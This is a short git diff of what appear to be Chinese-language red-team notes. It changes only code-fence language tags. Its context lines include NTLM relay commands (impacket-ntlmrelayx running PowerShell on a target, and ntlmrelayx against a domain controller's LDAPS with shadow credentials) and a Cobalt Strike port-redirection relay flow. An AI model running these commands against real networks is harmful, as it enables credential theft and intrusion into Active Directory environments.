@@ -561,7 +561,7 @@ impacket-ntlmrelayx --no-http-server -smb2support -t <target_ip> -c "powershell 
 
 ### 通过 Cobalt Strike 中继
 
-```
+```text
 流程：
 1. WinDivert 将 445 重定向到 8445
 2. rportfwd 8445 转发到 Team Server:445
@@ -605,7 +605,7 @@ sudo proxychains ntlmrelayx.py -t ldaps://dc-2.dev.cyberbotic.io --shadow-creden
 
 ### 威胁分析框架
 
-```
+```text
 谁是对手？→ 目标是什么？→ 使用什么 TTP？→ 获得了哪些关键信息？
 → 将有意愿和能力阻止我们完成运营的对手视为威胁
 ```
